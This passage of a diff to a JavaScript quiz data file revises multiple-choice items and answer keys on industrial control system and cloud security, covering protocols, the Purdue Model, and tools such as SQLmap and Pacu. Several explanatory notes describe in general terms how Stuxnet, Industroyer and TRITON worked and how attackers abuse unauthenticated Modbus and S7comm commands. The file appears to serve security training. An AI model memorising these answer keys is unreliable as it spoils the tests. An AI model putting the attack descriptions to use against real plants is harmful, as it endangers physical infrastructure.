       "Programmable Logic Controller (PLC)"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "PLCs are industrial digital computers ruggedized for control of manufacturing processes and physical equipment."
+     ]
     },
     {
      "number": 138,
@@ -25903,14 +28325,20 @@ window.DESCRIPTION_SOURCE = {
       "What industrial SCADA protocol variant is widely deployed across North American electric power utilities and water management systems?"
      ],
      "options": [
+      "PROFIBUS",
+      "DNP3 (Distributed Network Protocol 3)",
+      "BACnet",
+      "CAN bus"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "DNP3 is an industrial protocol used in SCADA systems for electrical utilities and water treatment plants.",
+     "id_options": [
       "Level 2: Area Supervisory Control",
       "DNP3 (Distributed Network Protocol 3)",
       "Level 2 (Control Systems)",
       "Cloud"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "DNP3 is an industrial protocol used in SCADA systems for electrical utilities and water treatment plants."
+     ]
     },
     {
      "number": 139,
@@ -25919,14 +28347,20 @@ window.DESCRIPTION_SOURCE = {
       "Why containers are less secure that virtual machines?"
      ],
      "options": [
+      "A compromised container may cause a CPU starvation of the host.",
+      "Containers may fulfill disk space of the host.",
+      "Containers are attached to the same virtual network.",
+      "Host OS on containers has a larger surface attack."
+     ],
+     "correct_index": 3,
+     "origin": "description",
+     "note": "Containers are less secure than virtual machines because they share the same host operating system kernel. This increases the attack surface of the host OS. If an attacker exploits a vulnerability in a container, they might escalate privileges and gain access to the underlying host system, affecting all other containers.",
+     "id_options": [
       "Distributed Network Protocol 3 (DNP3 / IEEE 1815)",
       "Safety Instrumented System (SIS) / Emergency Shutdown (ESD)",
       "Host OS on containers has a larger surface attack.",
       "Disable CAPTCHA and account lockout policy methods"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "Containers are less secure than virtual machines because they share the same host operating system kernel. This increases the attack surface of the host OS. If an attacker exploits a vulnerability in a container, they might escalate privileges and gain access to the underlying host system, affecting all other containers."
+     ]
     },
     {
      "number": 140,
@@ -25935,14 +28369,20 @@ window.DESCRIPTION_SOURCE = {
       "According to the Purdue Enterprise Reference Architecture (PERA / ISA-95), at which level do Human-Machine Interfaces (HMIs) and supervisory SCADA control workstations operate?"
      ],
      "options": [
+      "Level 0: Physical Process",
+      "Level 1: Basic Control",
+      "Level 2: Area Supervisory Control",
+      "Level 4: Business Planning and Logistics"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "The Purdue Model defines: Level 0 = Physical Process (sensors/pumps), Level 1 = Basic Control (PLCs, RTUs executing real-time logic loops), Level 2 = Area Control (HMIs, supervisory operator consoles), Level 3 = Site Operations (Historians, MES), Level 3.5 = Industrial DMZ (IDMZ), and Level 4/5 = Enterprise Business IT.",
+     "id_options": [
       "Programmable Logic Controller (PLC)",
       "Level 2: Area Supervisory Control",
       "Level 4 (Business Logistics Systems)",
       "Rockwell Automation / Allen-Bradley"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "The Purdue Model defines: Level 0 = Physical Process (sensors/pumps), Level 1 = Basic Control (PLCs, RTUs executing real-time logic loops), Level 2 = Area Control (HMIs, supervisory operator consoles), Level 3 = Site Operations (Historians, MES), Level 3.5 = Industrial DMZ (IDMZ), and Level 4/5 = Enterprise Business IT."
+     ]
     },
     {
      "number": 141,
@@ -25951,14 +28391,20 @@ window.DESCRIPTION_SOURCE = {
       "What industrial hardware unit sits at Level 1 of the Purdue Model, directly reading physical sensor inputs and controlling physical actuators using programmed ladder logic?"
      ],
      "options": [
+      "Programmable Logic Controller (PLC)",
+      "Data Historian",
+      "Manufacturing Execution System (MES)",
+      "Human-Machine Interface (HMI)"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "A PLC is a ruggedized industrial computer that operates in real-time execution cycles (scan input -> execute logic -> update output). PLCs read physical signals (temperature, pressure) from Level 0 and trigger mechanical actuators (valves, motors).",
+     "id_options": [
       "Level 2",
       "Critical Infrastructure",
       "Programmable Logic Controller (PLC)",
       "Level 5 (Enterprise Network)"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "A PLC is a ruggedized industrial computer that operates in real-time execution cycles (scan input -> execute logic -> update output). PLCs read physical signals (temperature, pressure) from Level 0 and trigger mechanical actuators (valves, motors)."
+     ]
     },
     {
      "number": 142,
@@ -25967,14 +28413,20 @@ window.DESCRIPTION_SOURCE = {
       "What dedicated safety hardware subsystem is designed to independently monitor industrial processes and automatically initiate emergency shutdowns if operating parameters exceed critical thresholds?"
      ],
      "options": [
+      "Basic Process Control System (BPCS) / Regulatory Control",
+      "Safety Instrumented System (SIS) / Emergency Shutdown (ESD)",
+      "Data Historian / Operations Logging",
+      "Distributed Control System (DCS) / Process Automation"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "An SIS operates independently of standard Basic Process Control Systems (BPCS / PLCs). Equipped with redundant sensors and safety logic solvers (such as Schneider Electric Triconex), an SIS ensures the plant fails into a safe state to prevent explosions, toxic releases, or equipment destruction.",
+     "id_options": [
       "Avoid using anti-malware tools to scan systems and networks",
       "Safety Instrumented System (SIS) / Emergency Shutdown (ESD)",
       "Locate control system networks and devices behind firewalls",
       "Host OS on containers has a larger surface attack."
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "An SIS operates independently of standard Basic Process Control Systems (BPCS / PLCs). Equipped with redundant sensors and safety logic solvers (such as Schneider Electric Triconex), an SIS ensures the plant fails into a safe state to prevent explosions, toxic releases, or equipment destruction."
+     ]
     },
     {
      "number": 143,
@@ -25983,14 +28435,20 @@ window.DESCRIPTION_SOURCE = {
       "What leading industrial automation manufacturer produces the SIMATIC S7 series of PLCs (S7-300, S7-400, S7-1200, S7-1500) widely targeted by industrial malware?"
      ],
      "options": [
+      "Siemens",
+      "Mitsubishi Electric",
+      "Schneider Electric",
+      "Rockwell Automation"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "Siemens SIMATIC S7 controllers are deployed globally in manufacturing, power generation, and critical infrastructure. They communicate over proprietary S7comm and S7comm-plus protocols and are programmed using Siemens TIA Portal or Step 7 engineering software.",
+     "id_options": [
       "Industrial Protocols",
       "Siemens",
       "Level 2: Area Supervisory Control",
       "Business Network"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "Siemens SIMATIC S7 controllers are deployed globally in manufacturing, power generation, and critical infrastructure. They communicate over proprietary S7comm and S7comm-plus protocols and are programmed using Siemens TIA Portal or Step 7 engineering software."
+     ]
     },
     {
      "number": 144,
@@ -25999,14 +28457,20 @@ window.DESCRIPTION_SOURCE = {
       "What industrial automation vendor manufactures the ControlLogix and CompactLogix PLC hardware lines communicating over the Common Industrial Protocol (CIP) / EtherNet/IP?"
      ],
      "options": [
+      "Mitsubishi Electric",
+      "Siemens",
+      "Rockwell Automation / Allen-Bradley",
+      "Schneider Electric"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "Rockwell Automation produces Allen-Bradley controllers widely deployed in North American manufacturing. ControlLogix PLCs use CIP (Common Industrial Protocol) encapsulated over TCP/UDP port 44818 (EtherNet/IP) for engineering access, I/O messaging, and SCADA integration.",
+     "id_options": [
       "Level 3 (Operational Systems/Site Operations)",
       "Network perimeter",
       "DNP3 (Distributed Network Protocol 3)",
       "Rockwell Automation / Allen-Bradley"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "Rockwell Automation produces Allen-Bradley controllers widely deployed in North American manufacturing. ControlLogix PLCs use CIP (Common Industrial Protocol) encapsulated over TCP/UDP port 44818 (EtherNet/IP) for engineering access, I/O messaging, and SCADA integration."
+     ]
     },
     {
      "number": 145,
@@ -26015,14 +28479,20 @@ window.DESCRIPTION_SOURCE = {
       "What hardware manufacturer produces the Modicon PLC line and the Triconex safety instrumented systems that were targeted by the TRITON (HatMan) malware?"
      ],
      "options": [
+      "Siemens",
+      "Schneider Electric",
+      "Emerson",
+      "Honeywell"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "Schneider Electric owns both the Modicon brand (the original creator of the Modbus protocol) and Triconex safety controllers. The TRITON malware specifically targeted Triconex SIS controllers communicating over the proprietary TriStation protocol to compromise industrial emergency shutdown systems.",
+     "id_options": [
       "Level 2: Area Supervisory Control",
       "Level 4 (Business Logistics Systems)",
       "Level 5 (Enterprise Network)",
       "Schneider Electric"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "Schneider Electric owns both the Modicon brand (the original creator of the Modbus protocol) and Triconex safety controllers. The TRITON malware specifically targeted Triconex SIS controllers communicating over the proprietary TriStation protocol to compromise industrial emergency shutdown systems."
+     ]
     },
     {
      "number": 146,
@@ -26436,14 +28906,20 @@ window.DESCRIPTION_SOURCE = {
       "What Modbus function code is used by industrial controllers to write a single digital on/off value to an actuator coil?"
      ],
      "options": [
+      "Function Code 06 (Write Single Register)",
+      "Function Code 05 (Write Single Coil)",
+      "Function Code 01 (Read Coils)",
+      "Function Code 03 (Read Holding Registers)"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "Standard Modbus function codes include: 01 (Read Coils), 02 (Read Discrete Inputs), 03 (Read Holding Registers), 04 (Read Input Registers), 05 (Write Single Coil), 06 (Write Single Register), and 16 (Write Multiple Registers). Attackers inject Function Code 05 or 16 to manipulate physical equipment setpoints.",
+     "id_options": [
       "Buffer overflow attack",
       "Protocol Abuse",
       "Function Code 05 (Write Single Coil)",
       "Code injection"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "Standard Modbus function codes include: 01 (Read Coils), 02 (Read Discrete Inputs), 03 (Read Holding Registers), 04 (Read Input Registers), 05 (Write Single Coil), 06 (Write Single Register), and 16 (Write Multiple Registers). Attackers inject Function Code 05 or 16 to manipulate physical equipment setpoints."
+     ]
     },
     {
      "number": 173,
@@ -26452,14 +28928,20 @@ window.DESCRIPTION_SOURCE = {
       "What SCADA communications protocol operating over TCP/UDP port 20000 is primarily deployed across North American electrical substations and water utilities?"
      ],
      "options": [
+      "IEC 60870-5-104",
+      "Distributed Network Protocol 3 (DNP3 / IEEE 1815)",
+      "Modbus TCP",
+      "PROFINET"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "DNP3 is optimized for telemetry and event-driven data acquisition over slow, unreliable serial and radio links. While Secure Authentication (SAv5) exists in IEEE 1815-2012, legacy DNP3 implementations transmit unencrypted control commands, allowing attackers to inject rogue trip signals.",
+     "id_options": [
       "Never isolate IoT devices on protected networks",
       "Disable CAPTCHA and account lockout policy methods",
       "Distributed Network Protocol 3 (DNP3 / IEEE 1815)",
       "Host OS on containers has a larger surface attack."
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "DNP3 is optimized for telemetry and event-driven data acquisition over slow, unreliable serial and radio links. While Secure Authentication (SAv5) exists in IEEE 1815-2012, legacy DNP3 implementations transmit unencrypted control commands, allowing attackers to inject rogue trip signals."
+     ]
     },
     {
      "number": 174,
@@ -26468,14 +28950,20 @@ window.DESCRIPTION_SOURCE = {
       "What proprietary protocol operating over TCP port 102 (ISO-on-TCP) is used by engineering workstations to communicate with Siemens SIMATIC S7 PLCs?"
      ],
      "options": [
+      "PROFINET DCP",
+      "Modbus TCP",
+      "EtherNet/IP (CIP)",
+      "Siemens S7comm / S7comm-plus"
+     ],
+     "correct_index": 3,
+     "origin": "description",
+     "note": "S7comm handles PLC programming, memory variable reading/writing, and CPU diagnostics. Legacy S7comm lacks cryptographic authentication, enabling attackers to send unauthenticated start/stop commands or upload rogue ladder logic blocks directly to the PLC.",
+     "id_options": [
       "Exploiting Unpatched Vulnerabilities",
       "Denial-of-service attack",
       "Siemens S7comm / S7comm-plus",
       "Industroyer (also known as Crashoverride)"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "S7comm handles PLC programming, memory variable reading/writing, and CPU diagnostics. Legacy S7comm lacks cryptographic authentication, enabling attackers to send unauthenticated start/stop commands or upload rogue ladder logic blocks directly to the PLC."
+     ]
     },
     {
      "number": 175,
@@ -26484,14 +28972,20 @@ window.DESCRIPTION_SOURCE = {
       "What open platform communications standard operating on port 4840 provides a cross-platform, service-oriented architecture with built-in encryption and digital certificate authentication?"
      ],
      "options": [
+      "OPC Data Access (OPC DA / DCOM)",
+      "Modbus Secure",
+      "MTConnect",
+      "OPC Unified Architecture (OPC UA)"
+     ],
+     "correct_index": 3,
+     "origin": "description",
+     "note": "OPC UA was designed by the OPC Foundation to replace legacy Windows DCOM-based OPC-DA. It provides cross-platform client-server telemetry with built-in security features, including mutual X.509 certificate authentication, AES encryption, and digital signatures.",
+     "id_options": [
       "OPC Unified Architecture (OPC UA)",
       "Side-channel attack",
       "Common Industrial Protocol (CIP)",
       "Function Code 05 (Write Single Coil)"
-     ],
-     "correct_index": 0,
-     "origin": "description",
-     "note": "OPC UA was designed by the OPC Foundation to replace legacy Windows DCOM-based OPC-DA. It provides cross-platform client-server telemetry with built-in security features, including mutual X.509 certificate authentication, AES encryption, and digital signatures."
+     ]
     },
     {
      "number": 176,
@@ -26500,14 +28994,20 @@ window.DESCRIPTION_SOURCE = {
       "What communication protocol operating over UDP port 47808 is the standard for Building Automation and Control networks (HVAC, lighting, elevator systems)?"
      ],
      "options": [
+      "Modbus RTU",
+      "KNXnet/IP",
+      "LonWorks over TCP port 1628",
+      "BACnet (Building Automation and Control networks)"
+     ],
+     "correct_index": 3,
+     "origin": "description",
+     "note": "BACnet (ASHRAE/ANSI/ISO 16484-5) enables computerized building automation devices to communicate. Unsecured BACnet/IP broadcasts state messages and commands in cleartext over UDP port 47808, allowing building system tampering if the building network is penetrated.",
+     "id_options": [
       "TRITON (also known as TRISIS or HatMan)",
       "BACnet (Building Automation and Control networks)",
       "Side-Channel Attack",
       "HMI-Based Attacks"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "BACnet (ASHRAE/ANSI/ISO 16484-5) enables computerized building automation devices to communicate. Unsecured BACnet/IP broadcasts state messages and commands in cleartext over UDP port 47808, allowing building system tampering if the building network is penetrated."
+     ]
     },
     {
      "number": 177,
@@ -26516,14 +29016,20 @@ window.DESCRIPTION_SOURCE = {
       "What historic 2010 cyber weapon targeted Siemens Step 7 software and S7-300 PLCs to secretly alter the rotational frequency of nuclear uranium enrichment centrifuges while reporting normal operations to operators?"
      ],
      "options": [
+      "Flame",
+      "Duqu",
+      "BlackEnergy",
+      "Stuxnet"
+     ],
+     "correct_index": 3,
+     "origin": "description",
+     "note": "Stuxnet was the first known malware to physically destroy industrial equipment. It spread via USB drives using four Windows zero-days, infected Siemens Step 7 engineering software, hooked S7comm communication DLLs, and injected malicious ladder logic blocks into S7-300 PLCs, causing centrifuges to tear themselves apart while playing back recorded normal telemetry to the SCADA HMI.",
+     "id_options": [
       "Credential management",
       "OPC Unified Architecture (OPC UA)",
       "Stuxnet",
       "Exploiting Unpatched Vulnerabilities"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "Stuxnet was the first known malware to physically destroy industrial equipment. It spread via USB drives using four Windows zero-days, infected Siemens Step 7 engineering software, hooked S7comm communication DLLs, and injected malicious ladder logic blocks into S7-300 PLCs, causing centrifuges to tear themselves apart while playing back recorded normal telemetry to the SCADA HMI."
+     ]
     },
     {
      "number": 178,
@@ -26532,14 +29038,20 @@ window.DESCRIPTION_SOURCE = {
       "What highly modular industrial malware was used in the December 2016 cyberattack against the Ukrainian electrical transmission substation in Pivnichna, speaking native industrial protocols including IEC 60870-5-104 and IEC 61850?"
      ],
      "options": [
+      "BlackEnergy",
+      "Industroyer (also known as Crashoverride)",
+      "Stuxnet",
+      "Havex"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "Industroyer directly automated the transmission of malicious industrial control packets over power grid protocols: IEC 60870-5-104, IEC 61850, IEC 60870-5-101, and OPC DA. It manipulated substation circuit breakers directly, opening transmission lines to de-energize the electrical grid without human operator assistance.",
+     "id_options": [
       "Malware attack",
       "Exploiting Enterprise-Specific Systems and Tools",
       "Code injection",
       "Industroyer (also known as Crashoverride)"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "Industroyer directly automated the transmission of malicious industrial control packets over power grid protocols: IEC 60870-5-104, IEC 61850, IEC 60870-5-101, and OPC DA. It manipulated substation circuit breakers directly, opening transmission lines to de-energize the electrical grid without human operator assistance."
+     ]
     },
     {
      "number": 179,
@@ -26548,14 +29060,20 @@ window.DESCRIPTION_SOURCE = {
       "What sophisticated malware framework discovered in 2017 targeted Schneider Electric Triconex Safety Instrumented System (SIS) controllers at a petrochemical plant in Saudi Arabia?"
      ],
      "options": [
+      "Havex",
+      "Stuxnet",
+      "BlackEnergy",
+      "TRITON (also known as TRISIS or HatMan)"
+     ],
+     "correct_index": 3,
+     "origin": "description",
+     "note": "TRITON interacted directly with Triconex safety controllers via the proprietary TriStation protocol. It injected malicious code into the controller's firmware memory to disable emergency shutdown logic, leaving the industrial plant vulnerable to physical failure or catastrophic explosion during subsequent operational tampering.",
+     "id_options": [
       "Buffer overflow attack",
       "Stuxnet",
       "TRITON (also known as TRISIS or HatMan)",
       "Industroyer (also known as Crashoverride)"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "TRITON interacted directly with Triconex safety controllers via the proprietary TriStation protocol. It injected malicious code into the controller's firmware memory to disable emergency shutdown logic, leaving the industrial plant vulnerable to physical failure or catastrophic explosion during subsequent operational tampering."
+     ]
     },
     {
      "number": 180,
@@ -26759,14 +29277,20 @@ window.DESCRIPTION_SOURCE = {
       "What automated Python tool is the industry standard for detecting and exploiting SQL injection vulnerabilities and taking over database servers?"
      ],
      "options": [
+      "SQLmap",
+      "Nmap",
+      "BBQSQL",
+      "Nikto"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "SQLmap is the premier open-source tool for automating SQLi detection and exploitation.",
+     "id_options": [
       "Flowmon",
       "ISA/IEC 62443",
       "ForeScout",
       "SQLmap"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "SQLmap is the premier open-source tool for automating SQLi detection and exploitation."
+     ]
     },
     {
      "number": 194,
@@ -26775,14 +29299,20 @@ window.DESCRIPTION_SOURCE = {
       "What hardware-enforced cybersecurity device permits physical network transmission in ONE direction ONLY, allowing OT telemetry to flow out to enterprise IT while physically preventing incoming cyberattacks?"
      ],
      "options": [
+      "Next-Generation Firewall with deny rules",
+      "Managed Switch with port mirroring",
+      "Unidirectional Security Gateway (Data Diode)",
+      "Bidirectional VPN Gateway"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "A Data Diode uses a physical optical LED transmitter on one side coupled to a photo-receiver on the other side with no physical return path. This hardware physics design guarantees that monitoring data and logs can exit the industrial plant, but zero bytes of network data (including malware, exploit packets, or commands) can enter.",
+     "id_options": [
       "ForeScout",
       "sqlmap",
       "Unidirectional Security Gateway (Data Diode)",
       "Industrial Demilitarized Zone (IDMZ)"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "A Data Diode uses a physical optical LED transmitter on one side coupled to a photo-receiver on the other side with no physical return path. This hardware physics design guarantees that monitoring data and logs can exit the industrial plant, but zero bytes of network data (including malware, exploit packets, or commands) can enter."
+     ]
     },
     {
      "number": 195,
@@ -26791,14 +29321,20 @@ window.DESCRIPTION_SOURCE = {
       "In the Purdue Model, what functional zone is placed at Level 3.5 to terminate all direct network connections between corporate IT networks and industrial OT networks?"
      ],
      "options": [
+      "Safety Zone (Level 0)",
+      "Industrial Demilitarized Zone (IDMZ)",
+      "Cell / Area Zone (Level 1)",
+      "Enterprise Zone (Level 4)"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "The Level 3.5 IDMZ strictly enforces that no direct routing, bridging, or shared authentication exists between the enterprise IT network (Level 4/5) and the industrial control network (Levels 0–3). All data exchanges must terminate on intermediate jump hosts or proxy servers inside the IDMZ.",
+     "id_options": [
       "Industrial Demilitarized Zone (IDMZ)",
       "Unidirectional Security Gateway (Data Diode)",
       "ForeScout",
       "SQLmap"
-     ],
-     "correct_index": 0,
-     "origin": "description",
-     "note": "The Level 3.5 IDMZ strictly enforces that no direct routing, bridging, or shared authentication exists between the enterprise IT network (Level 4/5) and the industrial control network (Levels 0–3). All data exchanges must terminate on intermediate jump hosts or proxy servers inside the IDMZ."
+     ]
     },
     {
      "number": 196,
@@ -26807,14 +29343,20 @@ window.DESCRIPTION_SOURCE = {
       "What international standard series provides comprehensive technical and organizational cybersecurity specifications for Industrial Automation and Control Systems (IACS)?"
      ],
      "options": [
+      "ISO/IEC 27001",
+      "NIST SP 800-53",
+      "ISA/IEC 62443",
+      "IEC 61508"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "ISA/IEC 62443 defines requirements for industrial cybersecurity, dividing systems into Security Levels (SL 1 through SL 4), establishing the concepts of Zones (logical groups of assets sharing common security requirements) and Conduits (secure communication channels connecting zones), and mandating defense-in-depth engineering.",
+     "id_options": [
       "Industrial Demilitarized Zone (IDMZ)",
       "ISA/IEC 62443",
       "ForeScout",
       "Flowmon"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "ISA/IEC 62443 defines requirements for industrial cybersecurity, dividing systems into Security Levels (SL 1 through SL 4), establishing the concepts of Zones (logical groups of assets sharing common security requirements) and Conduits (secure communication channels connecting zones), and mandating defense-in-depth engineering."
+     ]
     }
    ]
   },
@@ -27343,14 +29885,20 @@ window.DESCRIPTION_SOURCE = {
       "Under the Cloud Security Alliance (CSA) Shared Responsibility Model, which security layer remains the SOLE responsibility of the customer across ALL service models (IaaS, PaaS, and SaaS)?"
      ],
      "options": [
+      "Physical Data Center Security and Environmental Controls",
+      "Operating System and Runtime Patching",
+      "Data Governance, Classification, and Access Management (IAM)",
+      "Hypervisor Patching and Virtual Network Hardware"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "Data security, data classification, and Identity and Access Management (IAM) are always the customer's responsibility regardless of whether IaaS, PaaS, or SaaS is deployed.",
+     "id_options": [
       "Data Governance, Classification, and Access Management (IAM)",
       "Hybrid Cloud",
       "Cloud broker",
       "Public Cloud"
-     ],
-     "correct_index": 0,
-     "origin": "description",
-     "note": "Data security, data classification, and Identity and Access Management (IAM) are always the customer's responsibility regardless of whether IaaS, PaaS, or SaaS is deployed."
+     ]
     },
     {
      "number": 35,
@@ -27359,14 +29907,20 @@ window.DESCRIPTION_SOURCE = {
       "What open-source post-exploitation framework written in Python allows penetration testers to automate privilege escalation, IAM permission scanning, and data exfiltration specifically within AWS environments?"
      ],
      "options": [
+      "Trivy",
+      "Pacu",
+      "Prowler",
+      "CloudSploit Web"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "Pacu is the premier open-source AWS exploitation framework created by Rhino Security Labs for post-exploitation testing.",
+     "id_options": [
       "Account Hijacking / Insecure Credentials",
       "Pacu",
       "Public cloud",
       "Cloud broker"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "Pacu is the premier open-source AWS exploitation framework created by Rhino Security Labs for post-exploitation testing."
+     ]
     },
     {
      "number": 36,
@@ -27375,14 +29929,20 @@ window.DESCRIPTION_SOURCE = {
       "What multi-cloud security auditing tool assesses AWS, Azure, GCP, and Alibaba Cloud environments to generate interactive HTML security risk reports based on configuration APIs?"
      ],
      "options": [
+      "Pacu",
+      "Scout Suite",
+      "Trivy",
+      "kube-hunter"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "Scout Suite is an open-source multi-cloud security auditing tool that queries cloud provider APIs to identify security misconfigurations.",
+     "id_options": [
       "Data Governance, Classification, and Access Management (IAM)",
       "Private cloud",
       "Public Cloud",
       "Scout Suite"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "Scout Suite is an open-source multi-cloud security auditing tool that queries cloud provider APIs to identify security misconfigurations."
+     ]
     },
     {
      "number": 37,
@@ -27391,14 +29951,20 @@ window.DESCRIPTION_SOURCE = {
       "What cloud deployment model combines a private corporate datacenter with a public cloud provider, allowing workloads to burst into the public cloud during peak traffic demands via secure VPN links?"
      ],
      "options": [
+      "Multi-Tenant Public Cloud",
+      "Hybrid Cloud",
+      "Private Cloud",
+      "Community Cloud"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "Hybrid Cloud connects private infrastructure (on-premises) with public cloud infrastructure, enabling workload portability and cloud bursting.",
+     "id_options": [
       "Cloud broker",
       "Hybrid Cloud",
       "Function as a Service (FaaS) / Serverless",
       "Cloud Security Posture Management (CSPM)"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "Hybrid Cloud connects private infrastructure (on-premises) with public cloud infrastructure, enabling workload portability and cloud bursting."
+     ]
     },
     {
      "number": 38,
@@ -27407,14 +29973,20 @@ window.DESCRIPTION_SOURCE = {
       "What automated tool specializes in scanning container images, file systems, and Infrastructure as Code (IaC) Terraform templates for known security vulnerabilities and secrets?"
      ],
      "options": [
+      "Wireshark",
+      "Pacu",
+      "Trivy",
+      "Nikto"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "Trivy (by Aqua Security) is a comprehensive vulnerability and misconfiguration scanner for containers, git repositories, and IaC files.",
+     "id_options": [
       "Hybrid Cloud",
       "Trivy",
       "etcd",
       "Multi cloud"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "Trivy (by Aqua Security) is a comprehensive vulnerability and misconfiguration scanner for containers, git repositories, and IaC files."
+     ]
     },
     {
      "number": 39,
@@ -27423,14 +29995,20 @@ window.DESCRIPTION_SOURCE = {
       "What IAM misconfiguration practice allows an attacker who compromises a developer's access key to escalate privileges to full administrator access in AWS?"
      ],
      "options": [
+      "Rotating developer access keys every 30 days",
+      "Requiring multi-factor authentication for every developer login",
+      "Wildcard Permission Policies (\"Action\": \"*\", \"Resource\": \"*\") attached to developer roles",
+      "Attaching read-only policies to developer groups"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "Assigning wildcard policies (\"Action\": \"*\") grants unrestricted administrative privileges to any user or service holding that role.",
+     "id_options": [
       "Private by default (access is restricted exclusively to the bucket owner / account root).",
       "Monitor employee activities to detect any significant signs of cloud synchronization token abuses",
       "Wildcard Permission Policies (\"Action\": \"*\", \"Resource\": \"*\") attached to developer roles",
       "Never code the applications and OS components to restrict access to shared resources"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "Assigning wildcard policies (\"Action\": \"*\") grants unrestricted administrative privileges to any user or service holding that role."
+     ]
     },
     {
      "number": 40,
@@ -27439,14 +30017,20 @@ window.DESCRIPTION_SOURCE = {
       "What Cloud Security Alliance (CSA) threat classification describes vulnerabilities arising from unauthorized access keys embedded in public GitHub repositories?"
      ],
      "options": [
+      "Insecure Interfaces / Weak API Design",
+      "Denial of Service / Resource Exhaustion",
+      "Account Hijacking / Insecure Credentials",
+      "Data Loss / Missing Backups"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "Hardcoding cloud credentials in source code repositories leads to account hijacking and compromise of cloud control planes.",
+     "id_options": [
       "Community Cloud",
       "Public cloud",
       "Account Hijacking / Insecure Credentials",
       "Trivy"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "Hardcoding cloud credentials in source code repositories leads to account hijacking and compromise of cloud control planes."
+     ]
     },
     {
      "number": 41,
@@ -27455,14 +30039,20 @@ window.DESCRIPTION_SOURCE = {
       "What Cloud Native Computing Foundation (CNCF) database component stores the configuration state and cluster secrets for a Kubernetes cluster?"
      ],
      "options": [
+      "etcd",
+      "kubelet",
+      "CoreDNS",
+      "kube-proxy"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "etcd is the strongly consistent, distributed key-value store used by Kubernetes as its primary data store for all cluster data.",
+     "id_options": [
       "Cloud auditor",
       "etcd",
       "Security-as-a-service",
       "Network Access Control List (NACL)"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "etcd is the strongly consistent, distributed key-value store used by Kubernetes as its primary data store for all cluster data."
+     ]
     },
     {
      "number": 42,
@@ -27471,14 +30061,20 @@ window.DESCRIPTION_SOURCE = {
       "What execution model allows developers to run event-triggered code snippets (e.g., AWS Lambda) without provisioning, managing, or patching underlying virtual machines?"
      ],
      "options": [
+      "Container as a Service (CaaS) / Orchestration",
+      "Software as a Service (SaaS) / Hosted Apps",
+      "Function as a Service (FaaS) / Serverless",
+      "Infrastructure as a Service (IaaS) / Virtual Machines"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "Serverless / FaaS executes functions in ephemeral containers managed dynamically by the cloud provider.",
+     "id_options": [
       "PaaS",
       "Hybrid Cloud",
       "Function as a Service (FaaS) / Serverless",
       "Container-as-a-Service (CaaS)"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "Serverless / FaaS executes functions in ephemeral containers managed dynamically by the cloud provider."
+     ]
     },
     {
      "number": 43,
@@ -27487,14 +30083,20 @@ window.DESCRIPTION_SOURCE = {
       "What tool performs CIS Benchmark security assessment checks specifically against AWS cloud environments?"
      ],
      "options": [
+      "Pacu",
+      "MicroBurst",
+      "Prowler",
+      "S3Scanner"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "Prowler is an open-source security tool for AWS (and Azure/GCP) aligned with CIS Benchmarks.",
+     "id_options": [
       "Prowler",
       "Platform-as-a-Service (PaaS)",
       "Security-as-a-service",
       "Assigning allAuthenticatedUsers access permissions to the bucket"
-     ],
-     "correct_index": 0,
-     "origin": "description",
-     "note": "Prowler is an open-source security tool for AWS (and Azure/GCP) aligned with CIS Benchmarks."
+     ]
     },
     {
      "number": 44,
@@ -27503,14 +30105,20 @@ window.DESCRIPTION_SOURCE = {
       "What cloud storage security misconfiguration in Google Cloud Platform allows any user authenticated with ANY Google account to read bucket files?"
      ],
      "options": [
